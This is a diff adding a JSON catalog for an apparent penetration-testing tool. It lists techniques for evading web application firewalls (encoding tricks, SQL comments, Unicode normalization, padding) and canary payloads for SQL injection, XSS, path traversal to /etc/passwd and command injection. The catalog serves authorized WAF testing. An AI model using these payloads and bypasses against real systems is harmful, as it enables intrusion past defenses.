@@ -1,0 +1,130 @@
+{
+  "schema": 1,
+  "version": "1.0.0",
+  "updated": "2026-12-18",
+  "_notice": "Catalog of WAF evasion/mutation techniques and the canary payloads used to measure which techniques a target WAF blocks. Intended for AUTHORIZED testing only (your own assets or an engagement with written permission). The techniques listed here describe transformations applied to a payload before it is sent; the matching implementation lives in arsenal/plugins/waf_arsenal/evasions.rb and in auxiliary/scanner/http/waf_bypass_probe. 'id' values are the handles used by the `waf_bypass` console command and the module's TECHNIQUES option.",
+
+  "techniques": [
+    {
+      "id": "baseline",
+      "name": "Baseline (no mutation)",
+      "category": "generic",
+      "targets": ["any"],
+      "description": "Send the raw canary payload unchanged. Establishes whether the WAF blocks the signature at all; every other technique is compared against this result.",
+      "example": "' OR 1=1-- -"
+    },
+    {
+      "id": "case_random",
+      "name": "Random keyword casing",
+      "category": "generic",
+      "targets": ["sqli", "xss", "rce"],
+      "description": "Randomize the case of alphabetic characters. Defeats naive signatures that match fixed-case keywords (SELECT, script, union).",
+      "example": "' Or 1=1-- -  ->  ' oR 1=1-- -"
+    },
+    {
+      "id": "url_encode",
+      "name": "URL percent-encoding",
+      "category": "encoding",
+      "targets": ["any"],
+      "description": "Percent-encode every non-alphanumeric byte. Some WAFs inspect the raw request before the application decodes it, so encoded bytes slip past signature matches.",
+      "example": "<script> -> %3Cscript%3E"
+    },
+    {
+      "id": "double_url_encode",
+      "name": "Double URL encoding",
+      "category": "encoding",
+      "targets": ["any"],
+      "description": "Percent-encode, then percent-encode the percent signs again (%25...). Effective where the WAF decodes once but the backend decodes twice.",
+      "example": "' -> %2527"
+    },
+    {
+      "id": "sql_inline_comment",
+      "name": "SQL inline comments",
+      "category": "sqli",
+      "targets": ["sqli"],
+      "description": "Insert MySQL inline comments /**/ between tokens, breaking up keyword signatures while remaining syntactically valid for MySQL/MariaDB.",
+      "example": "UNION SELECT -> UNION/**/SELECT"
+    },
+    {
+      "id": "sql_versioned_comment",
+      "name": "MySQL versioned comments",
+      "category": "sqli",
+      "targets": ["sqli"],
+      "description": "Wrap keywords in MySQL versioned comments /*!50000SELECT*/ which MySQL executes but many signatures ignore.",
+      "example": "SELECT -> /*!50000SELECT*/"
+    },
+    {
+      "id": "whitespace_alt",
+      "name": "Alternative whitespace",
+      "category": "generic",
+      "targets": ["sqli", "rce"],
+      "description": "Replace spaces with equivalent separators (tab %09, newline %0a, carriage return %0d, vertical tab %0b, form feed %0c, or SQL comment /**/). Bypasses signatures anchored on literal spaces.",
+      "example": "OR 1=1 -> OR%091=1"
+    },
+    {
+      "id": "sql_comment_terminators",
+      "name": "Comment / terminator swap",
+      "category": "sqli",
+      "targets": ["sqli"],
+      "description": "Swap the trailing SQL comment style (-- -, #, /*, ;%00) to defeat signatures keyed on a specific terminator.",
+      "example": "-- -  <->  #"
+    },
+    {
+      "id": "xss_html_entities",
+      "name": "HTML entity encoding",
+      "category": "xss",
+      "targets": ["xss"],
+      "description": "Encode payload characters as HTML numeric/decimal entities, which the browser decodes in rendering contexts but some filters miss.",
+      "example": "<  ->  &#60;"
+    },
+    {
+      "id": "xss_tag_breaking",
+      "name": "XSS tag/attribute obfuscation",
+      "category": "xss",
+      "targets": ["xss"],
+      "description": "Introduce superfluous whitespace, newlines and mixed case inside tags/attributes (e.g. <ImG/src onerror>) to break signature matches that expect canonical markup.",
+      "example": "<img src=x onerror=alert(1)> -> <ImG/src=x\\nonerror=alert(1)>"
+    },
+    {
+      "id": "null_byte",
+      "name": "Null-byte / control injection",
+      "category": "generic",
+      "targets": ["lfi", "traversal", "sqli"],
+      "description": "Insert URL-encoded null (%00) or other control bytes which can truncate parsing in some stacks and confuse signature engines.",
+      "example": "etc/passwd -> etc/passwd%00"
+    },
+    {
+      "id": "path_dot_obfuscation",
+      "name": "Path traversal obfuscation",
+      "category": "traversal",
+      "targets": ["lfi", "traversal"],
+      "description": "Obfuscate ../ sequences with ....// , ..%2f , ..%252f or mixed encodings that collapse back to ../ after decoding.",
+      "example": "../  ->  ....//  ->  ..%252f"
+    },
+    {
+      "id": "param_padding",
+      "name": "Payload padding",
+      "category": "generic",
+      "targets": ["any"],
+      "description": "Prepend a large block of benign bytes so the malicious portion falls outside the WAF's bounded inspection window (common on size-limited inline WAFs).",
+      "example": "AAAA...(8KB)...' OR 1=1-- -"
+    },
+    {
+      "id": "best_fit_unicode",
+      "name": "Unicode best-fit / overlong",
+      "category": "encoding",
+      "targets": ["sqli", "xss"],
+      "description": "Use Unicode characters that normalize to ASCII equivalents on the backend (e.g. full-width U+FF07 to apostrophe) but are not matched by ASCII signatures.",
+      "example": "'  ->  \uff07"
+    }
+  ],
+
+  "canaries": {
+    "_notice": "Signature tokens used to trigger WAF rules so their response can be measured. They are classic detection tokens, not working exploits, and reference only world-readable files. Only send them to targets you are authorized to test.",
+    "sqli": ["' OR 1=1-- -", "1' UNION SELECT NULL,NULL-- -", "' AND SLEEP(5)-- -", "1 OR 1=1"],
+    "xss": ["<script>alert(1)</script>", "<img src=x onerror=alert(1)>", "\"><svg/onload=alert(1)>"],
+    "lfi": ["../../../../etc/passwd", "/etc/passwd", "....//....//....//etc/passwd"],
+    "traversal": ["../../../../../../etc/passwd", "..%2f..%2f..%2fetc%2fpasswd"],
+    "rce": [";cat /etc/passwd", "| id", "$(id)", "`id`"]
+  }
+}
